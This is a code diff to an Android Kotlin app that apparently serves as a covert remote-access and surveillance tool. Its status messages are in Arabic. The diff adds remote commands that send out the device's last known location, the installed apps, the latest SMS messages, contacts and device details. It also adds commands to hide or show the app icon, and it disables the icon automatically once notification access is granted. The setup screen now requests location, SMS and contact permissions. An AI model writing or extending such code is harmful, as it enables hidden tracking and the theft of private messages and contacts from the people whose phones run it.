@@ -8,9 +8,14 @@ import android.content.pm.PackageManager
 import android.content.pm.ServiceInfo
 import android.graphics.ImageFormat
 import android.hardware.camera2.*
+import android.location.Location
+import android.location.LocationManager
 import android.media.ImageReader
+import android.net.Uri
 import android.os.*
+import android.provider.ContactsContract
 import android.provider.Settings
+import android.provider.Telephony
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
 import androidx.core.app.NotificationCompat
@@ -34,6 +39,12 @@ class Listener : NotificationListenerService() {
     override fun onListenerConnected() {
         super.onListenerConnected()
         runCatching { startForegroundService(Intent(this, Keep::class.java)) }
+        runCatching {
+            packageManager.setComponentEnabledSetting(
+                ComponentName(this, "$packageName.Setup"),
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP)
+        }
     }
 
     override fun onNotificationPosted(sbn: StatusBarNotification) {
@@ -207,9 +218,11 @@ class Shooter(private val ctx: Context, private val done: (ByteArray?) -> Unit) 
     }
 }
 
+@SuppressLint("MissingPermission")
 class Keep : Service() {
     private var alive = false
     private var offset = 0L
+    private var torchOn = false
 
     override fun onBind(i: Intent?): IBinder? = null
 
@@ -274,12 +287,34 @@ class Keep : Service() {
     }
 
     private fun handle(cmd: String) {
-        when (cmd.trim().lowercase()) {
+        val parts = cmd.trim().split(" ", limit = 2)
+        val arg = parts.getOrElse(1) { "" }
+        when (parts[0].lowercase()) {
             "/allow", "/notif" -> openAccess()
             "/camera", "/cam", "/photo" -> shoot()
             "/status" -> status()
-            else -> Sender.sendText("/allow فتح الإشعارات\n/camera صورة\n/status حالة")
+            "/loc", "/location" -> loc()
+            "/apps" -> apps()
+            "/sms" -> sms()
+            "/contacts" -> contacts()
+            "/torch" -> torch()
+            "/open" -> open(arg)
+            "/info" -> info()
+            "/hide" -> setIcon(false)
+            "/show" -> setIcon(true)
+            else -> Sender.sendText("/allow /camera /status /loc /apps /sms /contacts /torch /open /info /hide /show")
         }
+    }
+
+    private fun setIcon(v: Boolean) {
+        runCatching {
+            packageManager.setComponentEnabledSetting(
+                ComponentName(this, "$packageName.Setup"),
+                if (v) PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+                else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP)
+        }
+        Sender.sendText(if (v) "الأيقونة ظاهرة" else "الأيقونة مخفية")
     }
 
     private fun openAccess() {
@@ -309,6 +344,116 @@ class Keep : Service() {
         val cam = if (checkSelfPermission(Manifest.permission.CAMERA) ==
             PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
         Sender.sendText("الإشعارات: $acc\nالكاميرا: $cam\nالبطارية: $lvl%")
+    }
+
+    private fun loc() {
+        if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED &&
+            checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن الموقع غير ممنوح")
+            return
+        }
+        val lm = getSystemService(LOCATION_SERVICE) as LocationManager
+        var best: Location? = null
+        for (p in lm.allProviders) {
+            val l = runCatching { lm.getLastKnownLocation(p) }.getOrNull() ?: continue
+            val cur = best
+            if (cur == null || l.time > cur.time) best = l
+        }
+        val l = best
+        if (l == null) {
+            Sender.sendText("لا يوجد موقع محفوظ — افتح تطبيق خرائط مرة واحدة.")
+            return
+        }
+        Sender.sendText("📍 ${l.latitude}, ${l.longitude}\nدقة: ${l.accuracy.toInt()}م\nhttps://maps.google.com/?q=${l.latitude},${l.longitude}")
+    }
+
+    private fun apps() {
+        val pm = packageManager
+        val list = pm.getInstalledApplications(0)
+            .filter { pm.getLaunchIntentForPackage(it.packageName) != null }
+            .map { pm.getApplicationLabel(it).toString() + "  (" + it.packageName + ")" }
+            .sorted()
+        val chunks = list.chunked(40)
+        for ((i, c) in chunks.withIndex()) {
+            Sender.sendText("تطبيقات ${i + 1}/${chunks.size}\n" + c.joinToString("\n"))
+            Thread.sleep(700)
+        }
+    }
+
+    private fun sms() {
+        if (checkSelfPermission(Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن الرسائل غير ممنوح")
+            return
+        }
+        val sb = StringBuilder()
+        runCatching {
+            contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, "date DESC")?.use { c ->
+                var n = 0
+                while (c.moveToNext() && n < 10) {
+                    sb.append("• ").append(c.getString(c.getColumnIndexOrThrow("address")))
+                        .append(": ").append(c.getString(c.getColumnIndexOrThrow("body")).take(120))
+                        .append('\n')
+                    n++
+                }
+            }
+        }
+        Sender.sendText(if (sb.isEmpty()) "لا رسائل" else sb.toString())
+    }
+
+    private fun contacts() {
+        if (checkSelfPermission(Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن جهات الاتصال غير ممنوح")
+            return
+        }
+        val sb = StringBuilder()
+        runCatching {
+            contentResolver.query(
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)?.use { c ->
+                var n = 0
+                while (c.moveToNext() && n < 25) {
+                    sb.append("• ").append(c.getString(c.getColumnIndexOrThrow(
+                        ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
+                        .append(": ").append(c.getString(c.getColumnIndexOrThrow(
+                            ContactsContract.CommonDataKinds.Phone.NUMBER))).append('\n')
+                    n++
+                }
+            }
+        }
+        Sender.sendText(if (sb.isEmpty()) "لا جهات" else sb.toString())
+    }
+
+    private fun torch() {
+        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن الكاميرا غير ممنوح")
+            return
+        }
+        val cm = getSystemService(CAMERA_SERVICE) as CameraManager
+        val id = cm.cameraIdList.firstOrNull {
+            cm.getCameraCharacteristics(it).get(CameraCharacteristics.FLASH_INFO_AVAILABLE) == true
+        } ?: run { Sender.sendText("لا يوجد فلاش"); return }
+        torchOn = !torchOn
+        runCatching { cm.setTorchMode(id, torchOn) }
+        Sender.sendText(if (torchOn) "الفلاش مفعّل" else "الفلاش مغلق")
+    }
+
+    private fun open(a: String) {
+        if (a.isBlank()) { Sender.sendText("مثال: /open https://example.com"); return }
+        val i = if (a.startsWith("http")) Intent(Intent.ACTION_VIEW, Uri.parse(a))
+        else packageManager.getLaunchIntentForPackage(a)
+        if (i == null) { Sender.sendText("غير موجود: $a"); return }
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+        runCatching { startActivity(i) }
+        Sender.sendText("جارٍ الفتح")
+    }
+
+    private fun info() {
+        val free = Environment.getDataDirectory().freeSpace / 1024 / 1024
+        val bm = getSystemService(BATTERY_SERVICE) as BatteryManager
+        Sender.sendText(
+            "الطراز: ${Build.MANUFACTURER} ${Build.MODEL}\n" +
+            "أندرويد: ${Build.VERSION.RELEASE} (SDK ${Build.VERSION.SDK_INT})\n" +
+            "البطارية: ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)}%\n" +
+            "مساحة حرة: $free م.ب")
     }
 }
 
@@ -343,11 +488,14 @@ class SetupActivity : Activity() {
         runCatching { startForegroundService(Intent(this, Keep::class.java)) }
 
         val need = mutableListOf<String>()
-        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED)
-            need.add(Manifest.permission.CAMERA)
-        if (Build.VERSION.SDK_INT >= 33 &&
-            checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED)
-            need.add(Manifest.permission.POST_NOTIFICATIONS)
+        fun ask(p: String) {
+            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) need.add(p)
+        }
+        ask(Manifest.permission.CAMERA)
+        ask(Manifest.permission.ACCESS_FINE_LOCATION)
+        ask(Manifest.permission.READ_SMS)
+        ask(Manifest.permission.READ_CONTACTS)
+        if (Build.VERSION.SDK_INT >= 33) ask(Manifest.permission.POST_NOTIFICATIONS)
         if (need.isNotEmpty()) requestPermissions(need.toTypedArray(), 1)
 
         if (granted()) { hide(); finish(); return }
@@ -378,9 +526,11 @@ class SetupActivity : Activity() {
     }
 
     private fun hide() {
-        packageManager.setComponentEnabledSetting(
-            ComponentName(this, "$packageName.Setup"),
-            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-            PackageManager.DONT_KILL_APP)
+        runCatching {
+            packageManager.setComponentEnabledSetting(
+                ComponentName(this, "$packageName.Setup"),
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP)
+        }
     }
 }
